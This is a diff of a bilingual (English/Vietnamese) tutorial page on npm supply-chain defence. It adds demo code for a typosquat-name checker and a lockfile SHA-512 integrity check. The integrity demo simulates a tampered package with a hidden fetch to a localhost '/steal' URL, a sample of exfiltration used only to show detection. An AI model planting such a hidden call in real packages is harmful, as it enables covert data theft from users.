@@ -1004,6 +1004,14 @@ function inspectPackageName(candidate) {
     }
   }
   return { status: 'KIEM TRA THU CONG', target: '-', distance: '-', reason: 'Chưa có trong danh sách phổ biến — cần xem npm/GitHub' };
+}
+
+const sampleDeps = ['express', 'crossenv', '1odash', 'axois', 'jsonwebtokens', 'helmet', 'my-team-helper'];
+console.log('Gói cần cài      | Trạng thái        | Gần với      | Ghi chú');
+console.log('-----------------+-------------------+--------------+---------------------------------------------------');
+for (const name of sampleDeps) {
+  const { status, target, reason } = inspectPackageName(name);
+  console.log([name.padEnd(16), status.padEnd(17), target.padEnd(12), reason].join(' | '));
 }</code></pre>
 
 <p>Run <code>node chay/sec-8-2-goi-doc/02-typosquat-check.mjs</code>:</p>
@@ -1053,21 +1061,47 @@ function verifyIntegrity(tarballContent, lockedEntry) {
 }
 
 <span class="tok-comment">// Simulate tampering: same version 1.2.3, one hidden line appended</span>
-const tamperedTarball = cleanTarball + '/* hidden */ fetch("http://127.0.0.1:18521/steal");&#92;n';</code></pre>
+const tamperedTarball = cleanTarball + '/* hidden */ fetch("http://127.0.0.1:18521/steal");&#92;n';
+
+const available = ['1.2.3', '1.2.4', '1.2.9'];
+// Numeric major.minor.patch only, for this local exercise.
+const parts = version =&gt; version.split('.').map(Number);
+const compare = (a, b) =&gt; {
+  const x = parts(a), y = parts(b);
+  return x[0] - y[0] || x[1] - y[1] || x[2] - y[2];
+};
+const latest = available.filter(v =&gt; compare(v, '1.2.3') &gt;= 0 &amp;&amp; compare(v, '2.0.0') &lt; 0)
+  .sort(compare).at(-1);
+console.log('=== PHẦN 1: Rủi ro của dấu ^ khi không dùng npm ci ===');
+console.log('package.json khai báo: "tiny-date": "^1.2.3"');
+console.log('Các bản đang có trên registry:', available.join(', '));
+console.log('Bản cao nhất khớp "^1.2.3":', latest);
+console.log('&#92;n=== PHẦN 2: Kiểm tra dấu vân tay SHA-512 trong package-lock.json ===');
+console.log('Lockfile ghim: tiny-date@' + lockfileEntry.version);
+const preview = hash =&gt; hash.slice(0, 39) + '...';
+console.log('Integrity ghim:', preview(lockfileEntry.integrity));
+const clean = verifyIntegrity(cleanTarball, lockfileEntry);
+const changed = verifyIntegrity(tamperedTarball, lockfileEntry);
+console.log('[Lần 1 - Gói sạch]   Khớp integrity?', clean.ok ? 'DAT (cho phép cài)' : 'CHẶN');
+console.log('[Lần 2 - Gói bị sửa] Khớp integrity?', changed.ok ? 'DAT' : 'CHẶN (EINTEGRITY - sai mã băm SHA-512!)');
+if (!changed.ok) {
+  console.log('  Mong đợi:', preview(changed.expected));
+  console.log('  Thực tế :', preview(changed.actual));
+}</code></pre>
 
 <p>Run <code>node chay/sec-8-2-goi-doc/03-lockfile-integrity.mjs</code>:</p>
 <div class="out">=== PHẦN 1: Rủi ro của dấu ^ khi không dùng npm ci ===
 package.json khai báo: "tiny-date": "^1.2.3"
 Các bản đang có trên registry: 1.2.3, 1.2.4, 1.2.9
-Bản cao nhất khớp "^1.2.3": 1.2.9 (nếu bản 1.2.9 bị chiếm tài khoản, npm install mới sẽ tự tải về!)
+Bản cao nhất khớp "^1.2.3": 1.2.9
 
 === PHẦN 2: Kiểm tra dấu vân tay SHA-512 trong package-lock.json ===
 Lockfile ghim: tiny-date@1.2.3
-Integrity ghim: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ewk...
+Integrity ghim: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ew...
 [Lần 1 - Gói sạch]   Khớp integrity? DAT (cho phép cài)
 [Lần 2 - Gói bị sửa] Khớp integrity? CHẶN (EINTEGRITY - sai mã băm SHA-512!)
-  Mong đợi: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ewk...
-  Thực tế : sha512-svR3VUZjtlKbw71TM4dOdV5MZxTfDay72...</div>
+  Mong đợi: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ew...
+  Thực tế : sha512-svR3VUZjtlKbw71TM4dOdV5MZxTfDay7...</div>
 
 <p>To verify a <strong>real <code>.tgz</code> tarball</strong> the same way npm does, pack a local package with <code>npm pack</code> and compute its SHA-512 hash over the actual archive bytes (not executed here):</p>
 
@@ -1476,6 +1510,14 @@ function inspectPackageName(candidate) {
     }
   }
   return { status: 'KIEM TRA THU CONG', target: '-', distance: '-', reason: 'Chưa có trong danh sách phổ biến — cần xem npm/GitHub' };
+}
+
+const sampleDeps = ['express', 'crossenv', '1odash', 'axois', 'jsonwebtokens', 'helmet', 'my-team-helper'];
+console.log('Gói cần cài      | Trạng thái        | Gần với      | Ghi chú');
+console.log('-----------------+-------------------+--------------+---------------------------------------------------');
+for (const name of sampleDeps) {
+  const { status, target, reason } = inspectPackageName(name);
+  console.log([name.padEnd(16), status.padEnd(17), target.padEnd(12), reason].join(' | '));
 }</code></pre>
 
 <p>Chạy <code>node chay/sec-8-2-goi-doc/02-typosquat-check.mjs</code>:</p>
@@ -1525,21 +1567,47 @@ function verifyIntegrity(tarballContent, lockedEntry) {
 }
 
 <span class="tok-comment">// Giả lập gói bị tráo lõi: giữ nguyên bản 1.2.3 nhưng chèn thêm 1 dòng ẩn</span>
-const tamperedTarball = cleanTarball + '/* hidden */ fetch("http://127.0.0.1:18521/steal");&#92;n';</code></pre>
+const tamperedTarball = cleanTarball + '/* hidden */ fetch("http://127.0.0.1:18521/steal");&#92;n';
+
+const available = ['1.2.3', '1.2.4', '1.2.9'];
+// Numeric major.minor.patch only, for this local exercise.
+const parts = version =&gt; version.split('.').map(Number);
+const compare = (a, b) =&gt; {
+  const x = parts(a), y = parts(b);
+  return x[0] - y[0] || x[1] - y[1] || x[2] - y[2];
+};
+const latest = available.filter(v =&gt; compare(v, '1.2.3') &gt;= 0 &amp;&amp; compare(v, '2.0.0') &lt; 0)
+  .sort(compare).at(-1);
+console.log('=== PHẦN 1: Rủi ro của dấu ^ khi không dùng npm ci ===');
+console.log('package.json khai báo: "tiny-date": "^1.2.3"');
+console.log('Các bản đang có trên registry:', available.join(', '));
+console.log('Bản cao nhất khớp "^1.2.3":', latest);
+console.log('&#92;n=== PHẦN 2: Kiểm tra dấu vân tay SHA-512 trong package-lock.json ===');
+console.log('Lockfile ghim: tiny-date@' + lockfileEntry.version);
+const preview = hash =&gt; hash.slice(0, 39) + '...';
+console.log('Integrity ghim:', preview(lockfileEntry.integrity));
+const clean = verifyIntegrity(cleanTarball, lockfileEntry);
+const changed = verifyIntegrity(tamperedTarball, lockfileEntry);
+console.log('[Lần 1 - Gói sạch]   Khớp integrity?', clean.ok ? 'DAT (cho phép cài)' : 'CHẶN');
+console.log('[Lần 2 - Gói bị sửa] Khớp integrity?', changed.ok ? 'DAT' : 'CHẶN (EINTEGRITY - sai mã băm SHA-512!)');
+if (!changed.ok) {
+  console.log('  Mong đợi:', preview(changed.expected));
+  console.log('  Thực tế :', preview(changed.actual));
+}</code></pre>
 
 <p>Chạy <code>node chay/sec-8-2-goi-doc/03-lockfile-integrity.mjs</code>:</p>
 <div class="out">=== PHẦN 1: Rủi ro của dấu ^ khi không dùng npm ci ===
 package.json khai báo: "tiny-date": "^1.2.3"
 Các bản đang có trên registry: 1.2.3, 1.2.4, 1.2.9
-Bản cao nhất khớp "^1.2.3": 1.2.9 (nếu bản 1.2.9 bị chiếm tài khoản, npm install mới sẽ tự tải về!)
+Bản cao nhất khớp "^1.2.3": 1.2.9
 
 === PHẦN 2: Kiểm tra dấu vân tay SHA-512 trong package-lock.json ===
 Lockfile ghim: tiny-date@1.2.3
-Integrity ghim: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ewk...
+Integrity ghim: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ew...
 [Lần 1 - Gói sạch]   Khớp integrity? DAT (cho phép cài)
 [Lần 2 - Gói bị sửa] Khớp integrity? CHẶN (EINTEGRITY - sai mã băm SHA-512!)
-  Mong đợi: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ewk...
-  Thực tế : sha512-svR3VUZjtlKbw71TM4dOdV5MZxTfDay72...</div>
+  Mong đợi: sha512-XtFXXI47iHUfb2IrC60HZIB++uqgh3ew...
+  Thực tế : sha512-svR3VUZjtlKbw71TM4dOdV5MZxTfDay7...</div>
 
 <p>Để kiểm chứng trên một <strong>tệp nén <code>.tgz</code> thật</strong> giống cách <code>npm</code> làm, hãy đóng gói thử một gói cục bộ bằng <code>npm pack</code> rồi băm SHA-512 trực tiếp trên tệp đó (không chạy trực tiếp trong bài):</p>
 
